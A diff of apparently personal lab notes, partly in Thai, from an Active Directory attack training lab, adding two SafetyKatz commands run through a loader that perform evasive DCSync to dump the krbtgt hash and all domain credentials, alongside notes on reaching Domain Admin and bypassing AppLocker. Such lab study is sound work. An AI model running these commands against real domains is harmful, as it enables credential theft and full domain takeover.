@@ -56,6 +56,14 @@ winrs -r:dcorp-dc cmd /c "set username && set computername"
 ![[Pasted image 20260824134647.png]]
 เราเป็น DA แล้ว
 
+```Powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /user:dcorp\krbtgt" "exit"
+```
+
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /all /csv" "exit"
+```
+
 **• Escalate privilege to DA by abusing derivative local admin through dcorp-adminsrv.On dcorp-adminsrv, tackle application allowlisting using:** 
 	**– Gaps in Applocker rules.** 
 	**– Disable Applocker by modifying GPO applicable to dcorp-adminsrv**
